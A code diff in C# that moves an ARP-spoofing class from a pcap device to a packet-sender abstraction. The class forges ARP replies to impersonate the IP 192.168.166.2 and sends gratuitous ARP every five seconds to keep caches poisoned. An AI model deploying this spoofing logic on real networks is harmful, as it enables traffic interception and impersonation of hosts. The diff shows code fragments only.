@@ -203,18 +203,21 @@ public class Phase4
     public class ArpSpoofer
     {
         // private readonly ICaptureDevice _device;
-        private readonly LibPcapLiveDevice? _device;
+        // private readonly LibPcapLiveDevice? _device;
         private readonly byte[] _myMac; // 我们的 MAC
         private readonly byte[] _fakeIP; // 要冒充的 IP （如 192.168.166.50）
+        private readonly PacketSender _sender;
 
         // 保存发现的 Switch 信息
         private byte[]? _switchMac;
         private byte[]? _switchIP;
 
         // public ArpSpoofer(ICaptureDevice device, byte[] myMac, byte[] fakeIP)
-        public ArpSpoofer(LibPcapLiveDevice? device, byte[] myMac, byte[] fakeIP)
+        // public ArpSpoofer(ICaptureDevice device, byte[] myMac, byte[] fakeIP)
+        public ArpSpoofer(PacketSender sender, byte[] myMac, byte[] fakeIP)
         {
-            _device = device;
+            // _device = device;
+            _sender = sender;
             _myMac = myMac;
             _fakeIP = fakeIP;
         }
@@ -272,8 +275,9 @@ public class Phase4
                 _switchIP // Switch 的 IP
             );
 
-            _device.SendPacket(reply);
-
+            // _device.SendPacket(reply);
+            _sender.Send(reply);
+            
             Console.WriteLine($"[ARP] √ 已发送 ARP Reply：{FormatIP(_fakeIP)} -> {FormatMac(_myMac)}");
         }
 
@@ -292,7 +296,7 @@ public class Phase4
                 _fakeIP // TargetIP = Sender IP (免费 ARP 的特征）
             );
 
-            _device.SendPacket(reply);
+            _sender.Send(reply);
             Console.WriteLine("[ARP] 发送免费 ARP 广播");
         }
 
@@ -304,7 +308,7 @@ public class Phase4
     }
     
     // 6. 使用示例
-    public static void StartARPSpoof()
+    public static void StartARPSpoof(PacketSender sender)
     {
         // 打开设备
         Phase1.TryGetTargetDevice(out var device);
@@ -314,7 +318,8 @@ public class Phase4
         byte[] myMac = { 0x54, 0x8D, 0x5A, 0x30, 0xD6, 0x8A };
         byte[] fakeIP = { 192, 168, 166, 2 };                  // 要冒充的 Eden IP
 
-        var spoofer = new ArpSpoofer(device as LibPcapLiveDevice, myMac, fakeIP);
+        // var spoofer = new ArpSpoofer(device as LibPcapLiveDevice, myMac, fakeIP);
+        var spoofer = new ArpSpoofer(sender, myMac, fakeIP);
         
         // 注册数据包处理
         device .OnPacketArrival += spoofer.OnPacketArrival;
@@ -324,7 +329,7 @@ public class Phase4
         
         // 定期发送免费 ARP （保持 ARP 缓存）
         var timer = new System.Timers.Timer(5000); // 每 5 秒
-        timer.Elapsed += (sender, e) => spoofer.SendGratuitousArp();
+        timer.Elapsed += (s, e) => spoofer.SendGratuitousArp();
         timer.Start();
         
         // 开始捕获
